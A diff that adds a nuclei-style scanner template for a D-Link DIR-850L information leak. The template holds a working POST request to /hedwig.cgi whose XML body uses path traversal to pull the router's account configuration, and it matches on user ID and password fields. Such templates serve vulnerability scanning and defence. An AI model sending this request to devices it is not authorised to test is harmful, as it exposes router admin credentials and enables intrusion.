@@ -1,0 +1,32 @@
+id: dlink-850L-info-leak
+name: Dlink Dir-850L Info Leak
+author: pikpikcu
+severity: info
+tags:
+- dlink
+- vuln
+- nuclei
+references:
+- https://xz.aliyun.com/t/2941
+info:
+  imported-from: nuclei
+requests:
+- method: POST
+  path:
+  - /hedwig.cgi
+  headers:
+    Cookie: uid=R8tBjwtFc8
+    Content-Type: text/xml
+  body: '<?xml version="1.0" encoding="utf-8"?><postxml><module><service>../../../htdocs/webinc/getcfg/DEVICE.ACCOUNT.xml</service></module></postxml>
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - </usrid>
+    - </password>
